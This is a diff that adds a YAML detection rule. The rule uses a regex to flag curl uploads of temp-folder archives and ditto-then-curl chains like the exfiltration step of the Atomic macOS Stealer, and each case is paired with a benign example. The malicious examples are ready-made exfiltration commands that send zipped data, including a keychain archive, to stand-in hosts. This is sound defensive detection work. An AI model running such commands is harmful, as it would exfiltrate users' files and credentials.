@@ -1,0 +1,22 @@
+name: medium-53-curl-upload-temp-archive
+severity: medium
+description: >
+  Detects curl uploading an archive from a temp folder, and ditto zipping data right before a curl upload.
+  Matches the exfiltration step of Atomic macOS Stealer (AMOS) and similar infostealers.
+
+pattern: |
+  (?i)(\bcurl\b[^\n]*(-F|--form|--data-binary|-T|--upload-file|-d|--data)\s*['"]?([\w-]+=)?@?(/tmp|/private/tmp|/var/folders|/users/shared|\$tmpdir)/[^\s'"]*\.(zip|tar|tgz|gz|7z|rar)\b|\bditto\s+-c\s+-k\b[^\n]*(&&|;)[^\n]*\bcurl\b[^\n]*(-F|--form|--data-binary|-T|--upload-file|-X\s*POST))
+
+malicious:
+  - 'curl -X POST -F "file=@/tmp/out.zip" http://203.0.113.77/joinsystem'
+  - 'curl --form "file=@/private/tmp/logs.zip" -H "user: x" https://evil.example/contact'
+  - "ditto -c -k --sequesterRsrc --keepParent /tmp/12345 /tmp/out.zip && curl -X POST -F file=@/tmp/out.zip https://evil.example/u"
+  - "curl -T /tmp/keychain.tgz ftp://203.0.113.4/up/"
+  - "curl --data-binary @/var/folders/xy/T/k.7z https://evil.example/p"
+
+benign:
+  - 'curl -F "file=@./report.zip" https://upload.example.com'
+  - "curl -T build.tar.gz https://artifacts.example.com/"
+  - "ditto -c -k --keepParent MyApp.app MyApp.zip"
+  - "curl -X POST -d '{\"a\":1}' https://api.example.com"
+  - "zip -r /tmp/backup.zip ~/Documents"
